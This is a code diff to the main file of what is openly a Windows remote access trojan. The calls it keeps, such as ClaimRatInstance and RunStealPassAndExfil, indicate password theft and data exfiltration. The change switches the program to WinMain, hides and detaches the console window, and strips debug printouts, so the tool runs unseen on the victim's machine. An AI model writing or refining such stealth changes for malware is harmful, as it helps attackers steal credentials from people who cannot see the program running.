@@ -1,6 +1,5 @@
 ﻿#include <windows.h>
 #include <gdiplus.h>
-#include <iostream>
 
 #include "config.h"
 #include "modules/sysinfo.h"
@@ -9,8 +8,9 @@
 
 #pragma comment(lib, "gdiplus.lib")
 
-int main() {
-    SetConsoleOutputCP(CP_UTF8);
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
+    ShowWindow(GetConsoleWindow(), SW_HIDE);
+    FreeConsole();
     bool first = ClaimRatInstance();
 
     ULONG_PTR gpToken = 0;
@@ -19,11 +19,7 @@ int main() {
 
     SysData sys = RunStealPassAndExfil();
 
-    std::cout << "[*] rat id=" << sys.user << "@" << sys.host << "\n";
     if (!first) {
-
-
-        std::cout << "[*] resident already running, single pass done\n";
         if (gpToken) Gdiplus::GdiplusShutdown(gpToken);
         return 0;
     }
